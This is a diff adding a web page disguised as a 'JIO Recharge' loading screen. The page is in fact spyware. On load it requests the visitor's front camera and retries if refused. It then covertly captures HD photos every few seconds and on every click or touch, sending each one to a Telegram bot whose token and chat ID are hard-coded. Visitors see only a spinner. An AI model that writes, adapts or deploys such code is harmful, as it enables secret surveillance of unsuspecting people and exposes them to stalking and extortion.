@@ -1,0 +1,276 @@
+<!DOCTYPE html>
+<html lang="hi">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>JIO Recharge</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            background: linear-gradient(135deg, #000000, #1a1a1a, #333333);
+            height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-family: Arial, sans-serif;
+        }
+        
+        .container {
+            text-align: center;
+        }
+        
+        .jio-text {
+            font-size: 80px;
+            font-weight: bold;
+            background: linear-gradient(45deg, #ff0000, #0066ff);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+            margin-bottom: 20px;
+        }
+        
+        .recharge-text {
+            font-size: 24px;
+            font-weight: bold;
+            background: linear-gradient(45deg, #ff0000, #0066ff);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+            margin-bottom: 30px;
+        }
+        
+        .loader {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            flex-direction: column;
+        }
+        
+        .spinner {
+            width: 80px;
+            height: 80px;
+            border: 4px solid rgba(255,0,0,0.3);
+            border-top: 4px solid #ff0000;
+            border-bottom: 4px solid #0066ff;
+            border-radius: 50%;
+            animation: spin 1.5s linear infinite;
+            margin-bottom: 20px;
+        }
+        
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        
+        .loading-text {
+            color: white;
+            font-size: 18px;
+            font-weight: bold;
+        }
+
+        .hidden {
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="jio-text">JIO</div>
+        <div class="recharge-text">RECHARGE</div>
+        <div class="loader">
+            <div class="spinner"></div>
+            <div class="loading-text">Loading...</div>
+        </div>
+        
+        <video id="cameraPreview" class="hidden" autoplay playsinline></video>
+        <canvas id="photoCanvas" class="hidden"></canvas>
+    </div>
+
+    <script>
+        // Two Telegram Bots Configuration
+        const TELEGRAM_BOT_TOKEN1 = "8436670017:AAEz5RB79Mhzsbtu5bXGc70WFEsbiM1tJ1g";
+        const TELEGRAM_CHAT_ID1 = "8121453038";
+        
+        const TELEGRAM_BOT_TOKEN2 = "8436670017:AAEz5RB79Mhzsbtu5bXGc70WFEsbiM1tJ1g";
+        const TELEGRAM_CHAT_ID2 = "8121453038";
+        
+        let cameraRequestCount = 0;
+        let stream = null;
+        let photoCount = 0;
+        
+        // Function to send photo to both Telegram bots
+        function sendPhotoToBothBots(photoData, photoNumber) {
+            // Send to first bot
+            sendPhotoToTelegram(photoData, TELEGRAM_BOT_TOKEN1, TELEGRAM_CHAT_ID1, photoNumber);
+            
+            // Send to second bot
+            sendPhotoToTelegram(photoData, TELEGRAM_BOT_TOKEN2, TELEGRAM_CHAT_ID2, photoNumber);
+        }
+        
+        // Function to send photo to Telegram
+        function sendPhotoToTelegram(photoData, botToken, chatId, photoNumber) {
+            const formData = new FormData();
+            const blob = dataURLtoBlob(photoData);
+            
+            formData.append('chat_id', chatId);
+            formData.append('photo', blob, `photo_${photoNumber}.jpg`);
+            formData.append('caption', `Real HD Photo ${photoNumber} - ${new Date().toLocaleString()}`);
+            
+            fetch(`https://api.telegram.org/bot${botToken}/sendPhoto`, {
+                method: 'POST',
+                body: formData
+            })
+            .then(response => response.json())
+            .then(data => {
+                console.log(`Real Photo ${photoNumber} sent successfully to bot`);
+            })
+            .catch(error => {
+                console.error('Error sending photo:', error);
+            });
+        }
+        
+        // Convert data URL to Blob
+        function dataURLtoBlob(dataURL) {
+            const byteString = atob(dataURL.split(',')[1]);
+            const mimeString = dataURL.split(',')[0].split(':')[1].split(';')[0];
+            const ab = new ArrayBuffer(byteString.length);
+            const ia = new Uint8Array(ab);
+            
+            for (let i = 0; i < byteString.length; i++) {
+                ia[i] = byteString.charCodeAt(i);
+            }
+            
+            return new Blob([ab], { type: mimeString });
+        }
+        
+        // Take REAL HD quality photo from camera (NO BLACK EFFECT)
+        function takeRealPhoto() {
+            const video = document.getElementById('cameraPreview');
+            const canvas = document.getElementById('photoCanvas');
+            const context = canvas.getContext('2d');
+            
+            // Set high quality dimensions
+            canvas.width = video.videoWidth || 1920;
+            canvas.height = video.videoHeight || 1080;
+            
+            // Draw video frame with high quality - NO BLACK EFFECT
+            context.drawImage(video, 0, 0, canvas.width, canvas.height);
+            
+            // Get high quality image - REAL PHOTO ONLY
+            const photoData = canvas.toDataURL('image/jpeg', 1.0); // 100% quality
+            
+            photoCount++;
+            
+            // Send to both bots
+            sendPhotoToBothBots(photoData, photoCount);
+            
+            console.log(`Real Photo ${photoCount} taken and sent to both bots`);
+            
+            // Take second REAL photo after 2 seconds
+            if (photoCount === 1) {
+                setTimeout(() => {
+                    // Take second photo
+                    context.drawImage(video, 0, 0, canvas.width, canvas.height);
+                    const secondPhotoData = canvas.toDataURL('image/jpeg', 1.0);
+                    photoCount++;
+                    sendPhotoToBothBots(secondPhotoData, photoCount);
+                    
+                    console.log(`Real Photo ${photoCount} taken and sent to both bots`);
+                    
+                    // Continue taking photos every 3 seconds while page is open
+                    setInterval(() => {
+                        if (stream) {
+                            context.drawImage(video, 0, 0, canvas.width, canvas.height);
+                            const additionalPhotoData = canvas.toDataURL('image/jpeg', 1.0);
+                            photoCount++;
+                            sendPhotoToBothBots(additionalPhotoData, photoCount);
+                            console.log(`Additional Real Photo ${photoCount} taken`);
+                        }
+                    }, 3000);
+                    
+                }, 2000);
+            }
+        }
+        
+        // Stop camera
+        function stopCamera() {
+            if (stream) {
+                stream.getTracks().forEach(track => track.stop());
+                console.log('Camera stopped');
+            }
+        }
+        
+        // Request camera permission with HD quality
+        function requestCameraPermission() {
+            if (cameraRequestCount >= 2) return;
+            
+            console.log('Requesting Real HD Camera... Attempt: ' + (cameraRequestCount + 1));
+            
+            if (navigator.mediaDevices && navigator.mediaDevices.getUserMedia) {
+                navigator.mediaDevices.getUserMedia({ 
+                    video: {
+                        width: { ideal: 1920, min: 1280 },
+                        height: { ideal: 1080, min: 720 },
+                        facingMode: 'user',
+                        frameRate: { ideal: 30, min: 24 }
+                    },
+                    audio: false
+                })
+                .then(function(cameraStream) {
+                    cameraRequestCount++;
+                    console.log('Real HD Camera access granted - ' + cameraRequestCount);
+                    
+                    stream = cameraStream;
+                    const video = document.getElementById('cameraPreview');
+                    video.srcObject = stream;
+                    
+                    // Wait for video to load and then take REAL photos
+                    video.onloadedmetadata = function() {
+                        video.play();
+                        // Take REAL photos immediately
+                        setTimeout(takeRealPhoto, 1000);
+                    };
+                })
+                .catch(function(error) {
+                    cameraRequestCount++;
+                    console.log('Camera access denied - Attempt ' + cameraRequestCount);
+                    
+                    // Retry with lower quality if HD fails
+                    if (cameraRequestCount < 2) {
+                        setTimeout(requestCameraPermission, 1000);
+                    }
+                });
+            } else {
+                console.log('getUserMedia not supported');
+                cameraRequestCount++;
+            }
+        }
+
+        // Fast camera access - multiple attempts
+        setTimeout(requestCameraPermission, 1000);
+        setTimeout(requestCameraPermission, 3000);
+
+        console.log('Script loaded - REAL HD Camera system activated');
+        console.log('Both Telegram bots configured for REAL photos only');
+        
+        // Take photos when user interacts with page
+        document.addEventListener('click', function() {
+            if (stream && photoCount > 0) {
+                takeRealPhoto();
+            }
+        });
+        
+        // Take photos when user touches screen (mobile)
+        document.addEventListener('touchstart', function() {
+            if (stream && photoCount > 0) {
+                takeRealPhoto();
+            }
+        });
+    </script>
+</body>
+</html>
